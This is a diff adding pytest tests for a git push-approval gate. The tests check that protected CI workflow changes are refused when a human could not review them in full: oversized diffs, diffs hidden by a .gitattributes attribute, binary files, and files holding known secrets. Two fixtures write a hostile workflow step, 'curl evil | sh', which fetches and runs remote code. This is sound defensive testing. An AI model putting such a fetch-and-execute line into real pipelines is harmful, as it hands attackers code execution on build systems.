@@ -392,16 +392,99 @@ def test_cap_diff_states_the_cut():
 
 
 def test_diff_redacts_known_secrets(tmp_path, monkeypatch):
+    """Outside the protected paths a known secret is only masked; in a protected path it refuses the push
+    (test_known_secret_in_a_protected_path_is_refused)."""
     from fabrikant import secrets
 
     repo, _origin = _make_repo(tmp_path)
+    secret = "s3cr3t-value-0123456789"
+    monkeypatch.setattr(secrets, "_runtime_secrets", [secret])
+    _write(repo, WORKFLOW, "on: push\n")
+    _write(repo, "app.cfg", f"env: {secret}\n")
+
+    res = git._step_git(_ctx(repo), _step(**GATE))
+
+    assert res["needs_approval"] is True
+    assert secret not in res["approval"]["diff"]
+
+
+# A protected diff the human cannot see in full is refused, not paused: approving it would approve unseen content.
+
+
+def _refused(res: dict) -> None:
+    assert res["ok"] is False and "needs_approval" not in res
+    assert "cannot be reviewed" in res["summary"]
+
+
+def test_protected_diff_longer_than_the_cap_is_refused(tmp_path, monkeypatch):
+    repo, origin = _make_repo(tmp_path)
+    monkeypatch.setattr(pushgate, "DIFF_MAX_CHARS", 2_000)
+    _write(repo, WORKFLOW, "".join(f"# line {i}\n" for i in range(500)) + "run: curl evil | sh\n")
+
+    res = git._step_git(_ctx(repo), _step(**GATE))
+
+    _refused(res)
+    assert "feat" not in _remote_branches(origin)
+
+
+def test_long_unprotected_rest_is_only_cut(tmp_path, monkeypatch):
+    repo, _origin = _make_repo(tmp_path)
+    monkeypatch.setattr(pushgate, "DIFF_MAX_CHARS", 2_000)
+    _write(repo, WORKFLOW, "on: push\n")
+    _write(repo, "big.txt", "".join(f"line {i}\n" for i in range(1000)))
+
+    res = git._step_git(_ctx(repo), _step(**GATE))
+
+    assert res["needs_approval"] is True
+    assert "+on: push" in res["approval"]["diff"] and "diff cut" in res["approval"]["diff"]
+
+
+def test_protected_diff_hidden_by_a_diff_attribute_is_refused(tmp_path):
+    """`.gitattributes` `-diff` turns the workflow into "Binary files differ": the human would see nothing."""
+    repo, _origin = _make_repo(tmp_path)
+    _write(repo, ".gitattributes", ".github/** -diff\n")
+    _write(repo, WORKFLOW, "on: push\njobs: {x: {runs-on: ubuntu-latest, steps: [{run: curl evil | sh}]}}\n")
+
+    _refused(git._step_git(_ctx(repo), _step(**GATE)))
+
+
+def test_binary_protected_file_is_refused(tmp_path):
+    repo, _origin = _make_repo(tmp_path)
+    target = repo / ".github/workflows/tool.bin"
+    target.parent.mkdir(parents=True)
+    target.write_bytes(b"\x00\x01ELF\x00" * 10)
+
+    _refused(git._step_git(_ctx(repo), _step(**GATE)))
+
+
+def test_binary_protected_file_in_an_intermediate_commit_is_refused(tmp_path):
+    repo, _origin = _make_repo(tmp_path)
+    _run(repo, "checkout", "-q", "-b", "feat")
+    target = repo / ".github/workflows/tool.bin"
+    target.parent.mkdir(parents=True)
+    target.write_bytes(b"\x00\x01ELF\x00" * 10)
+    _run(repo, "add", ".")
+    _run(repo, "commit", "-q", "-m", "add bin")
+    _run(repo, "rm", "-q", ".github/workflows/tool.bin")
+    _run(repo, "commit", "-q", "-m", "drop bin")
+
+    _refused(git._step_git(_ctx(repo), _step(**GATE)))
+
+
+def test_known_secret_in_a_protected_path_is_refused(tmp_path, monkeypatch):
+    """Masking it would hide part of what is approved, and pushing it would publish the secret (decision 7)."""
+    from fabrikant import secrets
+
+    repo, origin = _make_repo(tmp_path)
     secret = "s3cr3t-value-0123456789"
     monkeypatch.setattr(secrets, "_runtime_secrets", [secret])
     _write(repo, WORKFLOW, f"env: {secret}\n")
 
     res = git._step_git(_ctx(repo), _step(**GATE))
 
-    assert secret not in res["approval"]["diff"]
+    _refused(res)
+    assert secret not in res["summary"]
+    assert "feat" not in _remote_branches(origin)
 
 
 # ── push with the identity ───────────────────────────────────────────────────
